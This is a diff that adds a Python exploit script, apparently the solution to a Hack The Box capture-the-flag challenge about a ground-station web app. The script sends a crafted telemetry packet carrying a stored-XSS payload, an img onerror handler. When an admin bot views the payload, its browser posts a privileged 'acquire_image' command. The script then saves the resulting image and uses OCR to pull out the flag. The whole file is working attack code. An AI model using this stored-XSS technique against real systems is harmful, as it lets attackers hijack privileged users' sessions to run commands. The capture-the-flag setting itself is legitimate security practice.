@@ -1,0 +1,91 @@
+#!/usr/bin/env python3
+"""Trigger the admin bot's stored-XSS path and retrieve the live flag image.
+
+Usage: python3 autopawn.py.txt <host> <web-port> <telemetry-port>
+The PNG is written under /tmp; OCR is attempted if pytesseract is available.
+"""
+
+import argparse
+import base64
+import json
+import re
+import socket
+import sys
+import time
+import urllib.request
+from pathlib import Path
+
+
+def get_json(url):
+    with urllib.request.urlopen(url, timeout=40) as response:
+        return json.loads(response.read())
+
+
+def make_packet(payload):
+    size = 6 + len(payload)
+    packet_length = size - 7
+    header = bytes((
+        0x00,
+        0x01,
+        0xC0,
+        0x00,
+        (packet_length >> 8) & 0xFF,
+        packet_length & 0xFF,
+    ))
+    return header + payload
+
+
+def main():
+    parser = argparse.ArgumentParser()
+    parser.add_argument("host")
+    parser.add_argument("web_port", type=int)
+    parser.add_argument("telemetry_port", type=int)
+    args = parser.parse_args()
+
+    base = f"http://{args.host}:{args.web_port}"
+    initial = get_json(base + "/api/telemetry")
+    image_count = len(initial.get("images", []))
+
+    js = (
+        "fetch('/api/command',{method:'POST',headers:{'Content-Type':'application/json'},"
+        "body:JSON.stringify({command:'acquire_image'})})"
+    )
+    payload = f'<img src=x onerror="{js}">'.encode("ascii")
+    packet = make_packet(payload)
+
+    with socket.create_connection((args.host, args.telemetry_port), timeout=10) as sock:
+        sock.sendall(packet)
+
+    print("[+] Sent telemetry packet; waiting for the admin bot to acquire an image")
+    for _ in range(30):
+        time.sleep(2)
+        telemetry = get_json(base + "/api/telemetry")
+        images = telemetry.get("images", [])
+        if len(images) > image_count:
+            image_data = base64.b64decode(images[-1]["data"])
+            output = Path("/tmp/groundstation_flag.png")
+            output.write_bytes(image_data)
+            print(f"[+] Flag image: {output}")
+            try:
+                import pytesseract
+                from PIL import Image
+
+                text = pytesseract.image_to_string(Image.open(output))
+                match = re.search(r"HTB\{[^}]+\}", text)
+                if match:
+                    print(match.group(0))
+                else:
+                    print(text)
+            except Exception:
+                print("[!] OCR unavailable; open the PNG to read the flag.")
+            return
+
+    raise SystemExit("[-] No new image appeared before timeout")
+
+
+if __name__ == "__main__":
+    try:
+        main()
+    except (OSError, urllib.error.URLError, ValueError) as exc:
+        print(f"[-] {exc}", file=sys.stderr)
+        raise SystemExit(1)
